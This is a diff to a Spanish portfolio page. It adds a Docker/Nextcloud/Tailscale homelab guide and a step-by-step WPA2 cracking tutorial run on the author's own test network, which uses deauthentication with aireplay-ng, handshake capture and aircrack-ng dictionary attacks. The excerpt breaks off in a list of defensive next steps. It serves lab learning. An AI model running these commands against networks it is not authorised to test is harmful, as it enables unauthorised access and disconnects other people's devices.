@@ -8,7 +8,7 @@
   <meta name="theme-color" content="#08080c">
 
   <link rel="icon" href="img/favicon.svg" type="image/svg+xml">
-  <link rel="stylesheet" href="css/style.css?v=5">
+  <link rel="stylesheet" href="css/style.css?v=13">
 </head>
 <body>
 
@@ -27,7 +27,6 @@
         <li><a href="arduino.html">Arduino</a></li>
         <li><a href="asir.html">ASIR</a></li>
         <li><a href="extras.html" aria-current="page">Extras</a></li>
-        <li><a href="blog.html">Blog</a></li>
         <li><a href="contacto.html">Contacto</a></li>
       </ul>
     </nav>
@@ -98,6 +97,15 @@
           </article>
 
         </div>
+
+        <!-- Nota a pie de sección: los certificados originales no se
+             publican en la web (decisión del usuario), pero se adjuntan
+             a quien los pida. Letra pequeña para que conste. -->
+        <p class="section__note">
+          Los certificados de acreditación no se publican en la web: se
+          adjuntan únicamente a quien los solicite, sin problema en
+          compartirlos de forma privada.
+        </p>
       </div>
     </section>
 
@@ -108,10 +116,631 @@
           <p class="eyebrow">Extras</p>
           <h2>Proyectos personales</h2>
         </header>
-        <p class="lead">
-          El homelab, scripts y demás construcciones propias irán llegando
-          cuando estén listos para enseñarse.
-        </p>
+        <!-- Homelab: nube privada con acceso remoto. Tarjeta de texto sin
+             miniatura (como las certificaciones); la documentación completa
+             se despliega con <details>/<summary>, sin JavaScript. -->
+        <div class="works">
+          <article class="work work--wide">
+            <div class="work__body">
+              <p class="work__tag">Homelab</p>
+              <h3 class="work__title">Nube privada con acceso remoto</h3>
+              <p class="work__desc">
+                Servidor Debian propio en casa, con Nextcloud montado sobre
+                Docker y acceso desde cualquier dispositivo mediante la VPN
+                de Tailscale.
+              </p>
+              <p class="work__meta">Debian · Docker · Nextcloud · Tailscale</p>
+              <details class="work__docs">
+                <summary>Ver la configuración paso a paso</summary>
+                <div class="docs">
+                  <p>Está apuntado paso a paso, tal y como lo fui configurando, para poder
+                  repetirlo o publicarlo sin exponer nada real: los usuarios, las IPs y
+                  los nombres de equipo que aparecen a continuación son genéricos, no los
+                  de mi red.</p>
+                  <hr />
+                  <h4 id="docker-y-nextcloud-la-nube">1. Docker y Nextcloud (la nube)</h4>
+                  <p>El primer paso para la configuración del servidor va a ser instalar
+                  Docker, ya que allí tendremos hosteadas nuestras herramientas, y la
+                  primera será Nextcloud (la nube), para así poder acceder desde cualquier
+                  sitio cuando instalemos Tailscale y lo tengamos configurado con todos
+                  los dispositivos de la arquitectura.</p>
+                  <h5 id="docker">1.1. Docker</h5>
+                  <pre class="bash"><code>sudo apt update &amp;&amp; sudo apt install ca-certificates curl
+sudo install -m 0755 -d /etc/apt/keyrings
+sudo curl -fsSL https://download.docker.com/linux/debian/gpg -o /etc/apt/keyrings/docker.asc
+sudo tee /etc/apt/sources.list.d/docker.sources &lt;&lt;EOF
+Types: deb
+URIs: https://download.docker.com/linux/debian
+Suites: $(. /etc/os-release &amp;&amp; echo &quot;$VERSION_CODENAME&quot;)
+Components: stable
+Signed-By: /etc/apt/keyrings/docker.asc
+EOF
+sudo chmod a+r /etc/apt/keyrings/docker.asc
+ls -l /etc/apt/keyrings/docker.asc
+# El ls debe mostrar -rw-r--r--. Después, la instalación:
+sudo apt update
+sudo apt install docker-ce docker-ce-cli containerd.io docker-compose-plugin
+# Comprobamos que funciona
+sudo docker run --rm hello-world
+sudo docker compose version
+sudo systemctl is-enabled docker</code></pre>
+                  <h5 id="nextcloud">1.2. Nextcloud</h5>
+                  <h6 id="carpetas-y-permisos">1.2.1. Carpetas y permisos</h6>
+                  <pre class="bash"><code>sudo mkdir -p /srv/nextcloud/data
+sudo chown 33:33 /srv/nextcloud/data      # uid 33 = www-data dentro del contenedor
+sudo chmod 750 /srv/nextcloud/data
+sudo chown $USER: /srv/nextcloud
+cd /srv/nextcloud</code></pre>
+                  <h6 id="contraseñas-fuera-del-compose">1.2.2. Contraseñas (fuera del
+                  compose)</h6>
+                  <pre class="bash"><code>umask 077
+cat &gt; .env &lt;&lt;EOF
+MYSQL_ROOT_PASSWORD=$(openssl rand -base64 24 | tr -d &#39;/+=&#39;)
+MYSQL_PASSWORD=$(openssl rand -base64 24 | tr -d &#39;/+=&#39;)
+NEXTCLOUD_ADMIN_USER=CAMBIA_ESTE_USUARIO
+NEXTCLOUD_ADMIN_PASSWORD=CAMBIA_ESTA_CONTRASEÑA
+EOF
+nano .env</code></pre>
+                  <p>Editamos las últimas líneas del nano con el usuario y la contraseña
+                  establecida.</p>
+                  <h6 id="compose.yaml">1.2.3. Compose.yaml</h6>
+                  <p>Creamos el fichero .yml — compose.yml</p>
+                  <pre class="yaml"><code>services:
+  db:
+    image: mariadb:12.3
+    restart: unless-stopped
+    command: --transaction-isolation=READ-COMMITTED
+    environment:
+      MARIADB_ROOT_PASSWORD: ${MYSQL_ROOT_PASSWORD}
+      MARIADB_DATABASE: nextcloud
+      MARIADB_USER: nextcloud
+      MARIADB_PASSWORD: ${MYSQL_PASSWORD}
+    volumes:
+      - db_data:/var/lib/mysql
+    security_opt:
+      - no-new-privileges:true
+
+  redis:
+    image: redis:8-alpine
+    restart: unless-stopped
+    security_opt:
+      - no-new-privileges:true
+
+  app:
+    image: nextcloud:35-apache
+    restart: unless-stopped
+    depends_on: [db, redis]
+    ports:
+      - &quot;127.0.0.1:8080:80&quot;
+    environment:
+      MYSQL_HOST: db
+      MYSQL_DATABASE: nextcloud
+      MYSQL_USER: nextcloud
+      MYSQL_PASSWORD: ${MYSQL_PASSWORD}
+      REDIS_HOST: redis
+      NEXTCLOUD_ADMIN_USER: ${NEXTCLOUD_ADMIN_USER}
+      NEXTCLOUD_ADMIN_PASSWORD: ${NEXTCLOUD_ADMIN_PASSWORD}
+      PHP_MEMORY_LIMIT: 512M
+      PHP_UPLOAD_LIMIT: 2G
+    volumes:
+      - html:/var/www/html
+      - ./data:/var/www/html/data
+
+  cron:
+    image: nextcloud:35-apache
+    restart: unless-stopped
+    depends_on: [db, redis]
+    entrypoint: /cron.sh
+    volumes:
+      - html:/var/www/html
+      - ./data:/var/www/html/data
+
+volumes:
+  db_data:
+  html:</code></pre>
+                  <h6 id="arrancar-y-comprobar">1.2.4. Arrancar y comprobar</h6>
+                  <pre class="bash"><code># Desde la ruta donde tenemos el compose
+sudo docker compose up -d
+sudo docker compose logs -f app</code></pre>
+                  <p>La primera vez, Nextcloud se instala solo (1–2 minutos). Sal con
+                  Ctrl+C cuando el log muestre que Apache está funcionando. Luego:</p>
+                  <pre class="bash"><code>sudo docker compose ps
+sudo docker compose exec -u www-data app php occ status
+sudo docker compose exec -u www-data app php occ background:cron</code></pre>
+                  <h6 id="ajustes-básicos">1.2.5. Ajustes básicos</h6>
+                  <pre class="bash"><code># Comprobar que los datos van al sitio correcto
+sudo ls -la /srv/nextcloud/data
+sudo docker compose logs --tail 20 app
+# Ajustes de los contenedores
+sudo docker compose exec -u www-data app php occ config:system:set default_phone_region --value=&quot;ES&quot;
+sudo docker compose exec -u www-data app php occ config:system:set maintenance_window_start --type=integer --value=3
+sudo docker compose exec -u www-data app php occ db:add-missing-indices
+sudo docker compose exec -u www-data app php occ maintenance:repair --include-expensive
+sudo docker compose exec -u www-data app php occ config:system:get memcache.locking</code></pre>
+                  <h6 id="entrar-desde-el-ordenador-de-sobremesa">1.2.6. Entrar desde el
+                  ordenador de sobremesa</h6>
+                  <p>Abrimos un puente con el servidor para poder acceder</p>
+                  <pre class="bash"><code>ssh -N -L 8080:127.0.0.1:8080 operador@192.168.1.x</code></pre>
+                  <p>Desde el navegador: <a href="http://127.0.0.1:8080/"
+                  class="uri">http://127.0.0.1:8080/</a></p>
+                  <p>⚠️ Esta conexión es provisional, ya que no está configurado
+                  Tailscale, cuando se configure, se tendrá que acceder desde la IP que le
+                  asigne Tailscale al servidor.</p>
+                  <h6 id="configuración-del-disco-para-nextcloud">1.2.7. Configuración del
+                  disco para Nextcloud</h6>
+                  <ul>
+                  <li>Montamos el HDD de 1TB en el servidor</li>
+                  </ul>
+                  <pre class="bash"><code>sudo mkdir -p /mnt/nextcloud-data
+# Montamos el disco
+sudo mount /dev/sdb1 /mnt/nextcloud-data
+# Comprobamos que está montado
+df -h /mnt/nextcloud-data</code></pre>
+                  <ul>
+                  <li>Configurar el montaje automático</li>
+                  </ul>
+                  <p>Editamos: sudo nano /etc/fstab y añadimos al final del archivo</p>
+                  <pre class="bash"><code>UUID=xxxxxxxx-xxxx-xxxx-xxxx-xxxxxxxxxxxx /mnt/nextcloud-data ext4 defaults 0 2
+
+# Comprobamos que es válida la configuración
+sudo mount -a</code></pre>
+                  <ul>
+                  <li>Preparar permisos para Docker</li>
+                  </ul>
+                  <pre class="bash"><code>sudo chown -R 33:33 /mnt/nextcloud-data
+# 33 es el usuario habitual de Apache dentro de Nextcloud
+sudo chmod 750 /mnt/nextcloud-data</code></pre>
+                  <ul>
+                  <li>Identificamos la configuración de Docker (desde /srv/nextcloud)</li>
+                  </ul>
+                  <pre class="bash"><code>ls -la
+sudo docker compose ps
+sudo docker compose config
+sudo docker compose exec -u www-data app php occ config:system:get datadirectory</code></pre>
+                  <h6 id="comprobar-volúmenes-actuales">1.2.8. Comprobar volúmenes
+                  actuales</h6>
+                  <ul>
+                  <li>Donde guarda Nextcloud los datos</li>
+                  </ul>
+                  <pre class="bash"><code>sudo docker compose exec -u www-data app php occ config:system:get datadirectory</code></pre>
+                  <ul>
+                  <li>Comprobar qué carpetas del servidor están conectadas al
+                  contenedor</li>
+                  </ul>
+                  <pre class="bash"><code>sudo docker inspect nextcloud-app-1 \
+  --format &#39;{{range .Mounts}}{{println .Source &quot;-&gt;&quot; .Destination}}{{end}}&#39;</code></pre>
+                  <ul>
+                  <li>Comprobar que el disco está montado</li>
+                  </ul>
+                  <pre class="bash"><code>findmnt /mnt/nextcloud-data</code></pre>
+                  <h6 id="comprobar-el-archivo-compose">1.2.9. Comprobar el archivo
+                  compose</h6>
+                  <pre class="bash"><code>cat compose.yml</code></pre>
+                  <h6 id="preparamos-el-almacenamiento">1.2.10. Preparamos el
+                  almacenamiento</h6>
+                  <pre class="bash"><code># Comprobamos dónde está montado el disco
+findmnt /mnt/nextcloud-data
+sudo ls -la /mnt/nextcloud-data</code></pre>
+                  <h6 id="activar-el-mantenimiento">1.2.11. Activar el mantenimiento</h6>
+                  <pre class="bash"><code>sudo docker compose exec -u www-data app php occ maintenance:mode --on
+sudo docker compose stop app cron</code></pre>
+                  <h6 id="copiar-los-datos-al-hdd">1.2.12. Copiar los datos al HDD</h6>
+                  <pre class="bash"><code>sudo rsync -aHAX --numeric-ids --info=progress2 \
+/srv/nextcloud/data/ \
+/mnt/nextcloud-data/
+# Comprobamos las copias realizadas
+sudo du -sh /srv/nextcloud/data
+sudo du -sh /mnt/nextcloud-data</code></pre>
+                  <h6 id="modificar-docker-compose">1.2.13. Modificar Docker Compose</h6>
+                  <pre class="bash"><code># Copia de seguridad
+sudo cp compose.yml compose.yml.backup
+# Editamos
+nano compose.yml</code></pre>
+                  <p>Sustituimos ./data:/var/www/html/data por
+                  /mnt/nextcloud-data:/var/www/html/data en el servicio app y cron,
+                  resultado esperado en los dos servicios</p>
+                  <pre class="yaml"><code>volumes:
+  - html:/var/www/html
+  - /mnt/nextcloud-data:/var/www/html/data</code></pre>
+                  <p>Guarda los cambios y valida la configuración:</p>
+                  <pre class="bash"><code>sudo docker compose config -q</code></pre>
+                  <p>Si no aparece ningún error, la sintaxis es correcta.</p>
+                  <h6 id="arrancar-nextcloud-con-el-nuevo-almacenamiento">1.2.14. Arrancar
+                  Nextcloud con el nuevo almacenamiento</h6>
+                  <pre class="bash"><code>sudo docker compose up -d app cron
+sudo docker compose ps
+# Verifica que el nuevo montaje está activo:
+sudo docker inspect nextcloud-app-1 \
+--format &#39;{{range .Mounts}}{{println .Source &quot;-&gt;&quot; .Destination}}{{end}}&#39;
+# Deberías de ver después:
+/mnt/nextcloud-data -&gt; /var/www/html/data</code></pre>
+                  <h6 id="reactivar-nextcloud">1.2.15. Reactivar Nextcloud</h6>
+                  <pre class="bash"><code># Si el montaje está correcto, desactiva el modo mantenimiento:
+sudo docker compose exec -u www-data app php occ maintenance:mode --off
+# Comprueba el estado:
+sudo docker compose exec -u www-data app php occ status
+# Y comprueba nuevamente el directorio de datos:
+sudo docker compose exec -u www-data app php occ config:system:get datadirectory
+# Debe devolver
+/var/www/html/data</code></pre>
+                  <p>Con esta configuración realizada ya quedaría completa la parte de
+                  Docker — Nextcloud, y ya quedaría activa la nube, ahora faltaría
+                  configurar Tailscale en el servidor para poder acceder desde cualquier
+                  dispositivo.</p>
+                  <hr />
+                  <h4 id="tailscale-y-acceso-remoto-vpn">2. Tailscale y acceso remoto
+                  (VPN)</h4>
+                  <p>Ahora vamos a instalar el servicio de VPN Tailscale. Como tenemos
+                  configurado el resto de dispositivos, lo que tenemos que hacer es
+                  conectar el servidor y ya se podrían comunicar entre sí fuera de la
+                  red.</p>
+                  <h5 id="instalar-y-conectar-el-servidor">2.1. Instalar y conectar el
+                  servidor</h5>
+                  <pre class="bash"><code>curl -fsSL https://tailscale.com/install.sh | sh</code></pre>
+                  <p>Comprobamos el servicio</p>
+                  <pre class="bash"><code>sudo systemctl enable --now tailscaled</code></pre>
+                  <p>Conectamos el servidor a Tailscale</p>
+                  <pre class="bash"><code>sudo tailscale up</code></pre>
+                  <p>Esto te mostrará una URL, te logueas y ya estaría.</p>
+                  <h5 id="configurar-tailscale-serve">2.2. Configurar Tailscale Serve</h5>
+                  <pre><code>sudo tailscale serve --bg http://127.0.0.1:8080</code></pre>
+                  <p>Accedemos y nos logueamos en la URL que nos aparece.</p>
+                  <h5 id="autorizar-la-ip-en-nextcloud">2.3. Autorizar la IP en
+                  Nextcloud</h5>
+                  <p>Consultamos dominios</p>
+                  <pre class="bash"><code>sudo docker compose exec -u www-data app php occ config:system:get trusted_domains</code></pre>
+                  <p>Añadimos nuestra IP</p>
+                  <pre class="bash"><code>sudo docker compose exec -u www-data app php occ config:system:set trusted_domains 1 --value=&quot;100.64.0.10&quot;</code></pre>
+                  <p>Ahora sí, con estas configuraciones realizadas podemos dar por
+                  finalizado el montaje: Docker instalado, Nextcloud activa como nube
+                  privada y la VPN configurada para el acceso remoto desde cualquier
+                  dispositivo.</p>
+
+                </div>
+              </details>
+            </div>
+          </article>
+<!-- Cracking WiFi: auditoría WPA2 en red de prueba propia. Igual que el
+             homelab: tarjeta de texto sin miniatura y documento desplegable
+             con <details>/<summary>. El contenido está saneado: sin datos
+             reales (MACs y rutas genéricas, sin nombre de autor). -->
+          <article class="work work--wide">
+            <div class="work__body">
+              <p class="work__tag">Pentesting</p>
+              <h3 class="work__title">Auditoría WPA2 en red de prueba</h3>
+              <p class="work__desc">
+                Captura del handshake WPA2 y cracking con aircrack-ng sobre
+                una red creada a propósito: ALFA AWUS036ACH en modo monitor,
+                análisis del 4-way handshake en Wireshark y los errores
+                reales del proceso.
+              </p>
+              <p class="work__meta">ALFA AWUS036ACH · Arch Linux · aircrack-ng · Wireshark</p>
+              <details class="work__docs">
+                <summary>Ver el tutorial paso a paso</summary>
+                <div class="docs">
+                  <p>Este tutorial enseña a capturar y crackear una red WPA2 de forma
+                  controlada usando hardware real (ALFA AWUS036ACH) y software
+                  profesional. <strong>No es teoría</strong>: aquí se documenta
+                  exactamente lo que funciona, los errores encontrados durante el proceso
+                  y cómo resolverlos.</p>
+                  <ul>
+                  <li>Nivel: principiante con Linux</li>
+                  <li>Tiempo real: 3-5 horas (incluyendo troubleshooting)</li>
+                  <li>Hardware: ALFA AWUS036ACH (Realtek RTL8812AU), Arch Linux</li>
+                  <li>Software: aircrack-ng, Wireshark, diccionario rockyou.txt</li>
+                  </ul>
+                  <hr />
+                  <h4 id="requisitos-previos">Requisitos previos</h4>
+                  <h5 id="hardware">Hardware</h5>
+                  <ul>
+                  <li>ALFA AWUS036ACH o similar (chipset Realtek RTL8812AU)</li>
+                  <li>Router con acceso al panel web</li>
+                  <li>Móvil o dispositivo WiFi para conectarse a la red de prueba</li>
+                  </ul>
+                  <h5 id="software">Software</h5>
+                  <pre class="bash"><code>aircrack-ng --version # &gt;=1.7
+wireshark --version   # &gt;=4.0
+lsusb --version       # incluido en linux-utils</code></pre>
+                  <h5 id="diccionario">Diccionario</h5>
+                  <pre class="bash"><code>ls -lh /ruta/donde/tengas/diccionario/rockyou.txt
+# Si no existe:
+sudo pacman -S wordlists</code></pre>
+                  <h4 id="parte-1-configurar-la-red-de-prueba-en-el-router">Parte 1:
+                  Configurar la red de prueba en el router</h4>
+                  <h5 id="paso-1.1-acceder-al-panel-del-router">Paso 1.1: Acceder al panel
+                  del router</h5>
+                  <h5 id="paso-1.2-crear-la-red-de-prueba-test-pentesting">Paso 1.2: Crear
+                  la red de prueba TEST-PENTESTING</h5>
+                  <p>En la sección “Configuración WLAN SSID”:</p>
+                  <ul>
+                  <li>Nombre SSID: <code>TEST-PENTESTING</code></li>
+                  <li>Encriptación: <code>WPA2-PSK-AES</code></li>
+                  <li>Contraseña: <code>test1234</code> (débil intencionalmente)</li>
+                  <li>Estado: Encendido</li>
+                  </ul>
+                  <p>Haz clic en <strong>Aplicar</strong> y espera 1-2 minutos a que la
+                  red aparezca.</p>
+                  <h4 id="parte-2-setup-de-la-alfa-awus036ach">Parte 2: Setup de la ALFA
+                  AWUS036ACH</h4>
+                  <h5 id="paso-2.1-verificar-que-la-alfa-está-conectada">Paso 2.1:
+                  Verificar que la ALFA está conectada</h5>
+                  <p>Conecta la ALFA por USB. Luego ejecuta:</p>
+                  <pre class="bash"><code>lsusb | grep -i realtek</code></pre>
+                  <p>Salida esperada:</p>
+                  <pre class="bash"><code>Bus 001 Device XXX: ID 0bda:8812 Realtek Semiconductor Corp.</code></pre>
+                  <p>Si no aparece, conecta el USB en otro puerto.</p>
+                  <h5 id="paso-2.2-verificar-la-interfaz-de-red">Paso 2.2: Verificar la
+                  interfaz de red</h5>
+                  <pre class="bash"><code>iwconfig</code></pre>
+                  <p>Busca una interfaz que diga “Realtek” (probablemente
+                  <code>wlan0</code>).</p>
+                  <h5 id="paso-2.3-activar-el-modo-monitor">Paso 2.3: Activar el modo
+                  monitor</h5>
+                  <p>Este es el paso crítico donde convertimos la ALFA en “escuchador” de
+                  tráfico WiFi.</p>
+                  <pre class="bash"><code># Detener servicios que bloqueen la interfaz
+sudo systemctl stop NetworkManager
+sudo systemctl stop wpa_supplicant
+# Matar procesos conflictivos
+sudo airmon-ng check kill
+# Activar modo monitor
+sudo airmon-ng start wlan0
+# Verificar
+iwconfig</code></pre>
+                  <p>Salida esperada:</p>
+                  <pre class="bash"><code>wlan0mon IEEE 802.11 ESSID:off/any Mode:Monitor Frequency:2.437 GHz Access Point: Not-Associated</code></pre>
+                  <h5 id="paso-2.4-verificar-que-ves-test-pentesting">Paso 2.4: Verificar
+                  que ves TEST-PENTESTING</h5>
+                  <pre class="bash"><code>sudo airodump-ng wlan0mon</code></pre>
+                  <p>Espera 30 segundos. Debe mostrar algo como:</p>
+                  <pre class="bash"><code>BSSID PWR Beacons CH ENC ESSID
+AA:BB:CC:DD:EE:FF -24 45 1 WPA2 TEST-PENTESTING</code></pre>
+                  <p>Presiona Ctrl+C para detener.</p>
+                  <h4 id="parte-3-captura-del-handshake-wpa2">Parte 3: Captura del
+                  handshake WPA2</h4>
+                  <h5 id="qué-es-el-handshake">¿Qué es el handshake?</h5>
+                  <p>Cuando un dispositivo se conecta a WiFi, el router y el dispositivo
+                  intercambian 4 paquetes especiales (handshake) que contienen <strong>el
+                  hash de la contraseña</strong>. Nuestro objetivo es capturar estos 4
+                  paquetes.</p>
+                  <h5 id="paso-3.1-iniciar-la-captura-orientada">Paso 3.1: Iniciar la
+                  captura orientada</h5>
+                  <p>En <strong>TERMINAL 1</strong>, ejecuta:</p>
+                  <pre class="bash"><code>BSSID=&#39;MAC del router&#39;
+CHANNEL=&#39;Canal en el que se encuentre&#39;
+OUTPUT_DIR=&#39;/ruta/donde/guardes/handshake&#39;
+sudo airodump-ng -c $CHANNEL --bssid $BSSID -w $OUTPUT_DIR wlan0mon</code></pre>
+                  <p>Deja esta terminal abierta y corriendo.</p>
+                  <h5 id="paso-3.2-conectar-el-móvil-a-test-pentesting">Paso 3.2: Conectar
+                  el móvil a TEST-PENTESTING</h5>
+                  <p>En tu móvil:</p>
+                  <h5 id="paso-3.3-capturar-el-handshake">Paso 3.3: Capturar el
+                  handshake</h5>
+                  <p>Vuelve a <strong>TERMINAL 1</strong> (donde corre airodump-ng). Verás
+                  que tu móvil aparece en la sección “CLIENTS”:</p>
+                  <pre class="bash"><code>BSSID STATION PWR Frames
+AA:BB:CC:DD:EE:FF 11:22:33:44:55:66 -45 15</code></pre>
+                  <p>Espera a que en la <strong>esquina superior derecha</strong>
+                  aparezca:</p>
+                  <pre class="bash"><code>WPA handshake: AA:BB:CC:DD:EE:FF</code></pre>
+                  <p>Una vez veas este mensaje, presiona <strong>Ctrl+C</strong> para
+                  detener la captura.</p>
+                  <p><strong>Recomendación importante: usar deauthentication</strong></p>
+                  <p>En futuras capturas, <strong>no esperes</strong> a que un dispositivo
+                  se conecte naturalmente. Usa deauthentication para forzar la reconexión
+                  (que genera el handshake más rápido):</p>
+                  <p>En <strong>TERMINAL 2</strong> (mientras corre airodump-ng en
+                  TERMINAL 1):</p>
+                  <pre class="bash"><code>MAC_DISPOSITIVO=&quot;11:22:33:44:55:66&quot; # La MAC del móvil (la STATION que ves en airodump-ng)
+BSSID=&quot;AA:BB:CC:DD:EE:FF&quot;
+sudo aireplay-ng --deauth 5 -a $BSSID -c $MAC_DISPOSITIVO wlan0mon</code></pre>
+                  <p>El dispositivo se desconectará y cuando se reconecte automáticamente,
+                  capturarás el handshake en segundos. Mucho más rápido que esperar.</p>
+                  <h5 id="paso-3.4-validar-que-capturaste-el-handshake">Paso 3.4: Validar
+                  que capturaste el handshake</h5>
+                  <pre class="bash"><code>aircrack-ng /ruta/de/trabajo/captura-01.cap</code></pre>
+                  <p>Salida esperada:</p>
+                  <ul>
+                  <li>Si ves <code>WPA (1 handshake)</code> — ✓ Válido. Continúa.</li>
+                  <li>Si ves <code>WPA (0 handshakes)</code> — ✗ Inválido. Repite los
+                  pasos 3.1-3.3 usando deauthentication.</li>
+                  </ul>
+                  <h4 id="parte-4-cracking-con-aircrack-ng">Parte 4: Cracking con
+                  aircrack-ng</h4>
+                  <h5 id="paso-4.1-crackear-la-contraseña">Paso 4.1: Crackear la
+                  contraseña</h5>
+                  <p>Aquí es donde intentamos descubrir la contraseña comparando el hash
+                  capturado contra un diccionario.</p>
+                  <pre class="bash"><code>aircrack-ng -w /ruta/donde/tengas/rockyou.txt /ruta/de/trabajo/captura-01.cap</code></pre>
+                  <p>Esto tardará algunos minutos. El progreso se mostrará como:</p>
+                  <pre class="bash"><code>[00:00:02] 36693/14344391 keys tested (17001.96 k/s)
+Time left: 14 minutes, 1 second 0.26%</code></pre>
+                  <p>Cuando encuentre la contraseña:</p>
+                  <pre class="bash"><code>KEY FOUND! [ test1234 ]
+Master Key: 95 11 A6 CF 8B E7 B1 A4 8D 4A 0F 2B 5C 42 BF 08
+93 58 0F 93 82 14 0A 34 56 DA 7D 5F BA 8D 7C 41</code></pre>
+                  <p>Tiempo real: &lt; 10 segundos (mucho más rápido de lo esperado porque
+                  “test1234” está cerca del inicio de rockyou.txt).</p>
+                  <h5 id="paso-4.2-validación-práctica">Paso 4.2: Validación práctica</h5>
+                  <p>Ahora verifica que la contraseña es correcta:</p>
+                  <h4 id="parte-5-análisis-con-wireshark">Parte 5: Análisis con
+                  Wireshark</h4>
+                  <h5 id="paso-5.1-abrir-el-archivo-de-captura">Paso 5.1: Abrir el archivo
+                  de captura</h5>
+                  <pre class="bash"><code>wireshark /ruta/de/trabajo/captura-01.cap</code></pre>
+                  <p>O si Wireshark está en otra máquina (como en este caso), transfiere
+                  el archivo por SSH:</p>
+                  <pre class="bash"><code># Desde Ubuntu (máquina local)
+scp usuario@[IP_ARCH]:/ruta/de/trabajo/captura-01.cap ~/Descargas/
+wireshark ~/Descargas/captura-01.cap</code></pre>
+                  <h5 id="paso-5.2-filtrar-por-eapol">Paso 5.2: Filtrar por EAPOL</h5>
+                  <p>En la caja de filtro (arriba en Wireshark), escribe
+                  <code>eapol</code> y presiona Enter.</p>
+                  <p>Verás exactamente <strong>4 paquetes EAPOL</strong> — estos son los
+                  paquetes del 4-way handshake WPA2:</p>
+                  <ul>
+                  <li>Frame 1: EAPOL Key (Message 1 of 4)</li>
+                  <li>Frame 2: EAPOL Key (Message 2 of 4)</li>
+                  <li>Frame 3: EAPOL Key (Message 3 of 4)</li>
+                  <li>Frame 4: EAPOL Key (Message 4 of 4)</li>
+                  </ul>
+                  <h5 id="qué-es-eapol">¿Qué es EAPOL?</h5>
+                  <p>EAPOL (Extensible Authentication Protocol over LAN) es el protocolo
+                  que usa WiFi para intercambiar las claves. El “4-way handshake” consiste
+                  en estos 4 paquetes donde:</p>
+                  <p>En estos 4 paquetes va el hash de la contraseña — por eso aircrack-ng
+                  puede extraerlo y crackearlo.</p>
+                  <h4 id="resumen-qué-lograste">Resumen: qué lograste</h4>
+                  <ul>
+                  <li>✓ Acceso al panel del router</li>
+                  <li>✓ Creación de red de prueba WPA2</li>
+                  <li>✓ Detección y activación de la ALFA en modo monitor</li>
+                  <li>✓ Captura del 4-way handshake WPA2</li>
+                  <li>✓ Cracking de contraseña en &lt;10 segundos</li>
+                  <li>✓ Validación práctica de la contraseña</li>
+                  <li>✓ Análisis forense con Wireshark</li>
+                  </ul>
+                  <p>Tiempo total: 3-5 horas (incluyendo esperas y troubleshooting).</p>
+                  <h4 id="errores-reales-y-cómo-resolverlos">Errores reales y cómo
+                  resolverlos</h4>
+                  <h5 id="error-1-modprobe-fatal-module-8812au-not-found">Error 1:
+                  <code>modprobe: FATAL: Module 8812au not found</code></h5>
+                  <p>Síntoma:</p>
+                  <pre class="bash"><code>$ sudo modprobe 8812au
+modprobe: FATAL: Module 8812au not found in directory /lib/modules/7.1.3-arch1-2</code></pre>
+                  <p>Causa:</p>
+                  <p>El driver RTL8812AU no está compilado para tu kernel.</p>
+                  <p>Solución:</p>
+                  <pre class="bash"><code># Instalar driver desde AUR
+yay -S rtl8812au-dkms-git
+# Esperar a que compile (~2-3 minutos)
+# Luego:
+sudo modprobe 8812au
+iwconfig # Debe aparecer wlan0 ahora</code></pre>
+                  <p>Si <code>yay</code> no está instalado:</p>
+                  <pre class="bash"><code>sudo pacman -S yay
+yay -S rtl8812au-dkms-git</code></pre>
+                  <h5 id="error-2-hcxpcaptool-command-not-found">Error 2:
+                  <code>hcxpcaptool: command not found</code></h5>
+                  <p>Síntoma:</p>
+                  <pre class="bash"><code>$ hcxpcaptool -z handshake.16800 archivo.cap
+zsh: command not found: hcxpcaptool</code></pre>
+                  <p>Causa:</p>
+                  <p>El paquete <code>hcxtools</code> de Arch está roto o incompleto en la
+                  versión del repositorio.</p>
+                  <p>Solución rápida:</p>
+                  <p>Usa <code>aircrack-ng</code> directamente en lugar de convertir a
+                  formato hashcat:</p>
+                  <pre class="bash"><code>aircrack-ng -w /usr/share/wordlists/rockyou.txt archivo.cap</code></pre>
+                  <p>Esto funciona igual de bien y evita problemas de compilación.</p>
+                  <p>Solución alternativa (si insistes en hcxtools):</p>
+                  <pre class="bash"><code>cd /tmp
+git clone https://github.com/ZerBea/hcxtools.git
+cd hcxtools
+sudo pacman -S openssl libpcap
+make
+sudo make install
+# Ahora sí funciona hcxpcaptool</code></pre>
+                  <h5 id="error-3-airmon-ng-start-no-crea-wlan0mon">Error 3:
+                  <code>airmon-ng start</code> no crea wlan0mon</h5>
+                  <p>Síntoma:</p>
+                  <pre class="bash"><code>$ sudo airmon-ng start wlan0
+Interface wlan0 doesn&#39;t support monitor mode</code></pre>
+                  <p>Causa:</p>
+                  <p>El driver no está cargado o la interfaz está bloqueada.</p>
+                  <p>Solución:</p>
+                  <pre class="bash"><code># Verificar qué driver está cargado
+lsmod | grep -i 8812
+# Debe mostrar: 8812au
+# Si no aparece:
+sudo modprobe 8812au
+# Matar procesos que bloqueen
+sudo airmon-ng check kill
+# Reintentar
+sudo airmon-ng start wlan0
+iwconfig # Debe mostrar wlan0mon con Mode: Monitor</code></pre>
+                  <h5 id="error-4-hashcat-deprecado-modo-2500">Error 4: Hashcat deprecado
+                  (modo 2500)</h5>
+                  <p>Síntoma:</p>
+                  <pre class="bash"><code>The plugin 2500 is deprecated and was replaced with plugin 22000.</code></pre>
+                  <p>Causa:</p>
+                  <p>Hashcat 7.x cambió el modo para WPA2.</p>
+                  <p>Solución:</p>
+                  <p>Usa aircrack-ng en su lugar (más simple y funciona igual):</p>
+                  <pre class="bash"><code>aircrack-ng -w rockyou.txt archivo.cap</code></pre>
+                  <p>Si insistes en hashcat, cambia <code>-m 2500</code> a
+                  <code>-m 22000</code> y convierte el <code>.cap</code> a
+                  <code>.hccapx</code> primero (tedioso).</p>
+                  <h4 id="competencias-que-demostraste">Competencias que demostraste</h4>
+                  <ul>
+                  <li>✓ Configuración de hardware WiFi avanzado</li>
+                  <li>✓ Activación de modo monitor en adaptadores USB</li>
+                  <li>✓ Análisis de tráfico 802.11</li>
+                  <li>✓ Captura de handshakes WPA2</li>
+                  <li>✓ Cracking de contraseñas con diccionario</li>
+                  <li>✓ Análisis forense de protocolos en Wireshark</li>
+                  <li>✓ Troubleshooting en Linux (compilación, módulos, dependencias)</li>
+                  <li>✓ Documentación técnica clara y reproducible</li>
+                  </ul>
+                  <h4 id="siguiente-paso">Siguiente paso</h4>
+                  <p>Una vez domines captura y cracking, el siguiente paso es
+                  <strong>defensa</strong>:</p>
+                  <ul>
+                  <li>Suricata IDS: detectar intentos de captura de handshakes</li>
